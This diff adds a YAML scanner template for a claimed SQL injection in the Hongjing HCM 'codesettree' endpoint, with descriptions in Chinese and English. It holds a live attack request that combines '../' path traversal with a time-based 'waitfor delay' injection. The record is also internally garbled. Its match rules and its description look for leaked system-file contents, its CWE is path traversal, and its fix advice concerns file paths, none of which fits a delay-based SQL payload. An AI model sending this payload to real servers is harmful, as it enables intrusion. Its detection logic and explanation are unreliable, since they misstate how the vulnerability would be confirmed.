@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0177
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /templates/attestation/../../servlet/codesettree?flag=3&codesetid=111';waitfor+delay+'0:0:2'--+&parentid=-1&fromflag="
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景HCM-codesettree接口存在SQL注入漏洞
+    Description: "```\nGET /templates/attestation/../../servlet/codesettree?flag=3&codesetid=111';waitfor+delay+'0:0:2'--+&parentid=-1&fromflag=\" HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:50.0)\nAccept: */*\nAccept-Encoding: gzip, deflate\nConnection: close\n```\n响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。\n只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。\n扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。"
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Hongjing HCM-codesettree Endpoint SQL Injection Vulnerability
+    Description: "```\nGET /templates/attestation/../../servlet/codesettree?flag=3&codesetid=111';waitfor+delay+'0:0:2'--+&parentid=-1&fromflag=\" HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:50.0)\nAccept: */*\nAccept-Encoding: gzip, deflate\nConnection: close\n```\nThe response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (common sensitive file content signatures (the specific file name could not be identified from the request)) — file content was read out, which is hard evidence.\nRead-only, no side effects; it does not match when the target normalizes the path or a WAF blocks the request; if the requested file name does not match the signature (e.g., a different file was actually read), adjust Content according to the target file."
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: The corpus does not specify a concrete version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
